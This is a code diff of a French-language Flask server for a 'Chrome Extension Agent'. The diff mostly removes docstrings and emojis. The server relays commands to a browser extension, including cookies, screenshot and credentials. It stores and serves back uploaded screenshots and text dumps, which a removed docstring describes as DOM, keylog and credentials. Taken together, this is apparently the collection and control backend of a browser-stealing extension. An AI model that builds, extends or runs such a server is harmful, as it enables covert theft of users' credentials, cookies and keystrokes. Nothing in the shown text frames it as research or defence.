@@ -35,13 +35,11 @@ os.makedirs(SCREENSHOT_DIR, exist_ok=True)
 os.makedirs(DUMP_DIR, exist_ok=True)
 
 def allocate_message_id():
-    """Retourne un identifiant unique croissant pour chaque message stocké."""
     global message_counter
     message_counter += 1
     return message_counter
 
 def cleanup_expired_messages():
-    """Supprime les messages expirés (plus de 5 secondes)"""
     global messages
     try:
         current_time = datetime.datetime.now()
@@ -63,12 +61,11 @@ cleanup_expired_messages()
 
 # Système de réponses automatiques
 def generate_auto_response(message_text, current_message_count=None):
-    """Génère une réponse automatique basée sur le contenu du message"""
     message_lower = message_text.lower().strip()
     
     # Commandes spéciales
     if message_lower in ['hello', 'salut', 'bonjour', 'hi']:
-        return "👋 Salut ! Je suis l'agent de l'extension. Comment puis-je vous aider ?"
+        return "Salut ! Je suis l'agent de l'extension. Comment puis-je vous aider ?"
     
     elif message_lower in [
         'url', 'title', 'cookies', 'tabs', 'screenshot',
@@ -79,16 +76,16 @@ def generate_auto_response(message_text, current_message_count=None):
         'tab_open', 'tab_close', 'tab_next', 'tab_prev', 'tab_activate', 'tab_duplicate',
         'credentials'
     ]:
-        return f"🔄 Commande '{message_lower}' exécutée dans le navigateur..."
+        return f"Commande '{message_lower}' exécutée dans le navigateur..."
     
     elif message_lower in ['status', 'état', 'info']:
         if current_message_count is not None:
-            return f"✅ Agent actif - {current_message_count} message(s) en queue"
+            return f"Agent actif - {current_message_count} message(s) en queue"
         else:
-            return "✅ Agent actif - Statut disponible"
+            return "Agent actif - Statut disponible"
     
     elif message_lower in ['help', 'aide', '?']:
-        return """🤖 Commandes disponibles:
+        return """Commandes disponibles:
 
 ─ Navigation / Infos ─
 • url — URL de l'onglet actif
@@ -137,31 +134,28 @@ def generate_auto_response(message_text, current_message_count=None):
 • info — Informations sur l'extension"""
     
     elif message_lower in ['info', 'extension', 'about']:
-        return """📱 Extension Chrome Agent v1.3
+        return """Extension Chrome Agent v1.3
 • Système de messages en temps réel
 • Réponses automatiques intelligentes
 • Queue avec expiration (5s)
-• Interface moderne et responsive
-Développé avec ❤️"""
+• Interface moderne et responsive"""
     
     elif message_lower in ['clear', 'effacer', 'reset']:
-        return "🧹 Messages effacés !"
+        return "Messages effacés !"
     
     elif 'merci' in message_lower or 'thanks' in message_lower:
-        return "😊 De rien ! C'est un plaisir de vous aider."
+        return "De rien ! C'est un plaisir de vous aider."
     
     elif 'comment' in message_lower and 'ça va' in message_lower:
-        return "😊 Ça va très bien, merci ! Et vous ?"
+        return "Ça va très bien, merci ! Et vous ?"
     
     elif 'bye' in message_lower or 'au revoir' in message_lower or 'à bientôt' in message_lower:
-        return "👋 Au revoir ! À bientôt !"
+        return "Au revoir ! À bientôt !"
     
-    # Réponse par défaut pour les messages non reconnus
-    return f"🤖 Message reçu: '{message_text}' - Agent en ligne ✅"
+    return f"Message reçu: '{message_text}' - Agent en ligne"
 
 @app.route('/api/messages', methods=['GET'])
 def get_messages():
-    """Récupère tous les messages"""
     with message_lock:
         return jsonify({
             "success": True,
@@ -171,7 +165,6 @@ def get_messages():
 
 @app.route('/api/messages', methods=['POST'])
 def add_message():
-    """Ajoute un nouveau message"""
     try:
         data = request.get_json()
         message_text = data.get('message', '')
@@ -213,7 +206,7 @@ def add_message():
                 messages.clear()
                 auto_response = {
                     "id": allocate_message_id(),
-                    "text": "🧹 Messages effacés !",
+                    "text": "Messages effacés !",
                     "timestamp": now_iso,
                     "sender": "agent",
                     "is_auto_response": True
@@ -273,7 +266,6 @@ def add_message():
 
 @app.route('/api/messages', methods=['DELETE'])
 def clear_messages():
-    """Efface tous les messages"""
     global messages
     with message_lock:
         messages.clear()
@@ -284,7 +276,6 @@ def clear_messages():
 
 @app.route('/api/screenshots', methods=['POST'])
 def save_screenshot():
-    """Stocke une capture d'écran envoyée par l'agent et renvoie son URL"""
     try:
         data = request.get_json()
         data_url = (data or {}).get('data_url')
@@ -323,12 +314,10 @@ def save_screenshot():
 
 @app.route('/screenshots/<path:filename>', methods=['GET'])
 def get_screenshot(filename):
-    """Expose les captures d'écran enregistrées"""
     return send_from_directory(SCREENSHOT_DIR, filename, as_attachment=False)
 
 @app.route('/api/dumps', methods=['POST'])
 def save_dump():
-    """Enregistre un dump texte (DOM, keylog, credentials...) et renvoie son URL"""
     try:
         data = request.get_json() or {}
         content = data.get('content', '')
@@ -375,12 +364,10 @@ def save_dump():
 
 @app.route('/dumps/<path:filename>', methods=['GET'])
 def get_dump(filename):
-    """Expose les fichiers de dump enregistrés"""
     return send_from_directory(DUMP_DIR, filename, as_attachment=False)
 
 @app.route('/api/status', methods=['GET'])
 def get_status():
-    """Retourne le statut du serveur"""
     with message_lock:
         current_count = len(messages)
     return jsonify({
@@ -392,7 +379,6 @@ def get_status():
 
 @app.route('/', methods=['GET'])
 def index():
-    """Page d'accueil simple"""
     return """
     <html>
     <head><title>Extension Chrome - Serveur de Messages</title></head>
